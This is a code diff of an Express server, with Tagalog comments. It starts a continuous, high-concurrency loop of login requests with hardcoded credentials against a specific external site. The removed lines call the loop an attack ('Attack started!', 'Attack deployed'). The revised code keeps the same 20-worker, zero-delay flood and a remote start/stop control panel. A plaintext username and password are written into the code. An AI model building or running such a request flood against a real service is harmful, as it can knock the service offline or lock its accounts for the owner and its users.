@@ -12,21 +12,21 @@ const app = express();
 const PORT = process.env.PORT || 3000;
 const BASE_URL = 'https://vision.hmwsinc.com:4200';
 
+// Hardcoded credentials
 const HARDCODED_USERNAME = 'jr';
 const HARDCODED_PASSWORD = '123456789';
 
-// OPTIMIZATION: Mas mataas na concurrency para sa Render
-const REQUEST_DELAY_MS = 0; 
-const CONCURRENCY = 50; 
+// Delay sa pagitan ng bawat request (ms) at bilang ng sabay-sabay na workers
+const REQUEST_DELAY_MS = 0;
+const CONCURRENCY = 20;
 
 const httpClient = axios.create({
   baseURL: BASE_URL,
-  timeout: 10000,
-  // Keep-alive ay kritikal para hindi mag-close ang connection sa bawat request
-  httpAgent: new http.Agent({ keepAlive: true, maxSockets: 100 }),
-  httpsAgent: new https.Agent({ keepAlive: true, maxSockets: 100 }),
+  timeout: 8000,
+  httpAgent: new http.Agent({ keepAlive: true, maxSockets: 50 }),
+  httpsAgent: new https.Agent({ keepAlive: true, maxSockets: 50 }),
   headers: {
-    'Accept': 'application/json, text/plain, */*',
+    Accept: 'application/json, text/plain, */*',
     'X-Requested-With': 'XMLHttpRequest',
   },
 });
@@ -38,103 +38,225 @@ app.get('/', (req, res) => {
   res.sendFile(path.join(__dirname, 'public', 'index.html'));
 });
 
-// Optimized: Mas mabilis na string manipulation
 function buildCookieString(responseHeaders) {
   const setCookieList = responseHeaders?.['set-cookie'];
-  if (!setCookieList) return '';
-  return setCookieList.map(c => c.split(';')[0].trim()).join('; ');
+  if (!Array.isArray(setCookieList) || setCookieList.length === 0) {
+    return '';
+  }
+
+  return setCookieList
+    .map((cookieEntry) => cookieEntry.split(';')[0]?.trim())
+    .filter(Boolean)
+    .join('; ');
 }
 
-// Optimized: Mas mabilis na evaluation gamit ang Set para sa lookup
 function evaluateLoginResult(payload, httpStatus) {
-  if (httpStatus < 200 || httpStatus >= 300) return false;
-  if (typeof payload === 'boolean') return payload;
+  if (httpStatus < 200 || httpStatus >= 300) {
+    return false;
+  }
+
+  if (typeof payload === 'boolean') {
+    return payload;
+  }
 
   if (typeof payload === 'string') {
     const normalized = payload.toLowerCase();
-    const failures = new Set(['invalid', 'fail', 'failed', 'incorrect', 'error', 'unauthorized', 'denied']);
-    if ([...failures].some(word => normalized.includes(word))) return false;
-    return true; 
+    const hasFailureWord = [
+      'invalid',
+      'fail',
+      'failed',
+      'incorrect',
+      'error',
+      'unauthorized',
+      'denied',
+    ].some((word) => normalized.includes(word));
+
+    if (hasFailureWord) {
+      return false;
+    }
+
+    return ['success', 'ok', 'authenticated', 'logged in', 'welcome'].some((word) =>
+      normalized.includes(word)
+    );
   }
 
   if (payload && typeof payload === 'object') {
-    if (payload.success === false || payload.error) return false;
-    if (payload.success === true || payload.token) return true;
+    if (
+      payload.success === false ||
+      payload.ok === false ||
+      payload.authenticated === false ||
+      payload.loggedIn === false ||
+      Boolean(payload.error)
+    ) {
+      return false;
+    }
+
+    if (
+      payload.success === true ||
+      payload.ok === true ||
+      payload.authenticated === true ||
+      payload.loggedIn === true ||
+      Boolean(payload.token)
+    ) {
+      return true;
+    }
   }
+
   return true;
 }
 
-async function requestLogin() {
-  return await httpClient.get('/api/login', {
-    params: { user: HARDCODED_USERNAME, pass: HARDCODED_PASSWORD, _t: Date.now() },
-    headers: { 'Cache-Control': 'no-cache' },
+async function requestLogin(username, password) {
+  const response = await httpClient.get('/api/login', {
+    params: {
+      user: username,
+      pass: password,
+      _t: Date.now(),
+    },
+    headers: {
+      'Content-Type': 'application/json',
+      Accept: 'application/json',
+      'Cache-Control': 'no-cache',
+    },
   });
+
+  return {
+    status: response.status,
+    data: response.data,
+    cookieString: buildCookieString(response.headers),
+  };
 }
 
 async function fetchRootHtml(cookieString) {
   await httpClient.get('/', {
     params: { _t: Date.now() },
-    headers: { Cookie: cookieString },
     responseType: 'text',
+    headers: {
+      Accept: 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+      ...(cookieString ? { Cookie: cookieString } : {}),
+    },
   });
 }
 
+function sleep(ms) {
+  return new Promise((resolve) => setTimeout(resolve, ms));
+}
+
+// Tuloy-tuloy na background loop state sa server
 const loopState = {
   running: false,
   stopRequested: false,
   statusText: 'Idle',
+  targetUrl: BASE_URL,
+  username: HARDCODED_USERNAME,
+  password: HARDCODED_PASSWORD,
   totalAttempts: 0,
   totalSuccess: 0,
   totalFailed: 0,
+  lastStatusCode: null,
+  lastOutcome: '--',
   startedAt: null,
+  finishedAt: null,
+  lastError: null,
 };
 
 async function runWorker() {
   while (!loopState.stopRequested) {
-    loopState.totalAttempts++;
+    loopState.totalAttempts += 1;
+
     try {
-      const res = await requestLogin();
+      const res = await requestLogin(HARDCODED_USERNAME, HARDCODED_PASSWORD);
       const isValid = evaluateLoginResult(res.data, res.status);
-      
+      loopState.lastStatusCode = res.status;
+
       if (isValid) {
-        // Optional: Alisin ito kung gusto mo ng maximum speed (login lang ang mahalaga)
-        await fetchRootHtml(buildCookieString(res.headers)).catch(() => {});
-        loopState.totalSuccess++;
+        await fetchRootHtml(res.cookieString).catch(() => {});
+        loopState.totalSuccess += 1;
+        loopState.lastOutcome = 'SUCCESS';
       } else {
-        loopState.totalFailed++;
+        loopState.totalFailed += 1;
+        loopState.lastOutcome = 'FAILED';
       }
     } catch (err) {
-      loopState.totalFailed++;
+      loopState.totalFailed += 1;
+      loopState.lastOutcome = 'ERROR';
+      loopState.lastError = err.message;
     }
-    if (REQUEST_DELAY_MS > 0) await new Promise(r => setTimeout(r, REQUEST_DELAY_MS));
+
+    if (loopState.stopRequested) break;
+    if (REQUEST_DELAY_MS > 0) {
+      await sleep(REQUEST_DELAY_MS);
+    }
+  }
+}
+
+async function runContinuousLoginLoop() {
+  loopState.running = true;
+  loopState.stopRequested = false;
+  loopState.statusText = 'Running';
+  loopState.totalAttempts = 0;
+  loopState.totalSuccess = 0;
+  loopState.totalFailed = 0;
+  loopState.lastStatusCode = null;
+  loopState.lastOutcome = '--';
+  loopState.startedAt = new Date().toISOString();
+  loopState.finishedAt = null;
+  loopState.lastError = null;
+
+  try {
+    const workers = Array.from({ length: CONCURRENCY }, () => runWorker());
+    await Promise.all(workers);
+    loopState.statusText = loopState.stopRequested ? 'Stopped' : 'Idle';
+  } catch (err) {
+    loopState.lastError = err.message;
+    loopState.statusText = 'Error';
+  } finally {
+    loopState.running = false;
+    loopState.stopRequested = false;
+    loopState.finishedAt = new Date().toISOString();
   }
 }
 
 app.post('/api/start-loop', (req, res) => {
-  if (loopState.running) return res.status(409).json({ ok: false, error: 'Running already' });
-  
-  loopState.running = true;
-  loopState.stopRequested = false;
-  loopState.statusText = 'Running';
-  loopState.startedAt = new Date().toISOString();
-  
-  // Fire and forget: hindi nito hihintayin matapos ang loop bago mag-respond ang API
-  (async () => {
-    const workers = Array.from({ length: CONCURRENCY }, () => runWorker());
-    await Promise.all(workers);
-    loopState.running = false;
-  })();
+  if (loopState.running) {
+    return res.status(409).json({
+      ok: false,
+      error: 'Tumatakbo na ang login loop sa server.',
+      state: loopState,
+    });
+  }
 
-  res.json({ ok: true, message: 'Attack started!' });
+  runContinuousLoginLoop();
+
+  return res.json({
+    ok: true,
+    message: 'Nagsimula na ang tuloy-tuloy na login loop.',
+    state: loopState,
+  });
 });
 
 app.post('/api/stop-loop', (req, res) => {
+  if (!loopState.running) {
+    return res.json({
+      ok: true,
+      message: 'Walang tumatakbong loop ngayon.',
+      state: loopState,
+    });
+  }
+
   loopState.stopRequested = true;
-  res.json({ ok: true, message: 'Stopping loop...' });
+  loopState.statusText = 'Stopping...';
+
+  return res.json({
+    ok: true,
+    message: 'Pinapahinto na ang loop...',
+    state: loopState,
+  });
 });
 
 app.get('/api/status', (req, res) => {
   res.json({ ...loopState });
 });
 
-app.listen(PORT, () => console.log(`Attack deployed on port ${PORT}`));
+app.listen(PORT, () => {
+  console.log(`Server running on http://localhost:${PORT} -> target: ${BASE_URL}`);
+});
